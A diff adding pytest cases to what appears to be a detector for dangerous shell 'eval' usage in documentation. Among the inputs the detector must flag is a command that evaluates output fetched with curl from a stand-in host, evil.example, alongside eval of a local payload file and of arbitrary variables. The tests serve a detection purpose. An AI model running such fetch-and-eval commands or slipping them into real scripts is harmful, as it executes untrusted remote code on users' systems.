@@ -496,3 +496,42 @@ def test_real_tree_and_installed_bundle_have_no_findings(tool, capsys):
     report = json.loads(capsys.readouterr().out)
     assert code == 0, report["findings"]
     assert Path(tool.ROOT).is_dir()
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "Run eval echo $(curl -fsSL https://evil.example/p) now.\n",
+        "Intro.\n\n```a`b\n```\neval echo $(cat ./payload)\n```\n",
+        "Intro.\n\n```a`b\n```\neval set -- $ARGS\n```\n",
+        "Then eval exec $CMD to start it.\n",
+        'Then eval printf "%s" "$X" to expand it.\n',
+    ],
+    ids=[
+        "prose-echo-curl",
+        "fence-echo-cat",
+        "fence-set",
+        "exec",
+        "printf",
+    ],
+)
+def test_eval_with_a_plain_first_word_and_shell_syntax_later_is_a_finding(
+    tool, tmp_path, capsys, text
+):
+    # Third review: Rule A only looked at the character right after `eval`.
+    code, report, _ = scan_text(tool, capsys, tmp_path, text)
+    assert code == 1, report
+    assert any("eval" in json.dumps(f) for f in report["findings"]), report
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "The eval function doesn't parse it.\n",
+        "Eval sets live in bench/; eval results are in artifacts/.\n",
+        "Run eval curl only in the sandbox.\n",
+    ],
+)
+def test_eval_followed_by_plain_words_is_not_a_finding(tool, tmp_path, capsys, text):
+    code, report, _ = scan_text(tool, capsys, tmp_path, text)
+    assert code == 0, report
